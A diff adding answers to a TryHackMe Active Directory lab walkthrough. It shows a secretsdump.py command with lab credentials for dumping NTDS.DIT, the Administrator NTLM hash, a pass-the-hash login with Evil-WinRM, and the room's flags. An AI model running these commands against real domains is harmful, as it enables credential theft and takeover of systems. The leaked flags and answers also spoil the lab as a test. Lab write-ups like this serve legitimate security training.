@@ -81,6 +81,36 @@ Paste the content in a file and run `base64 FILE -d`
 
 # Domain Privilege Escalation Elevating Privileges within the Domain
 ## What method allowed us to dump NTDS.DIT?
+Run `python3 secretsdump.py spookysec.local/backup:backup251786@IP` 
+**DRSUAPI**
+
+## What is the Administrators NTLM hash?
+**0e0363213e37b94221497260b0bcb4fc**
+
+## What method of attack could allow us to authenticate as the user without the password?
+**Pass the Hash**
+
+## Using a tool called Evil-WinRM what option will allow us to use a hash?
+**-h**
+
+# Flag Submission Flag Submission Panel
+## svc-admin
+Run `evil-winrm -i IP -u Administrator -H HASH`.
+After you are logged-in you can access the flag by using `cat /Users/svc-admin/Desktop/user.txt.txt`.
+
+**TryHackMe{K3rb3r0s_Pr3_4uth}**
+
+## backup
+Run `cat /Users/backup/Desktop/PrivEsc.txt`.
+
+**TryHackMe{B4ckM3UpSc0tty!}**
+
+## Administrator
+Run `cat /Users/Administrator/Desktop/root.txt`.
+
+**TryHackMe{4ctiveD1rectoryM4st3r}**
+
+
 
 
 
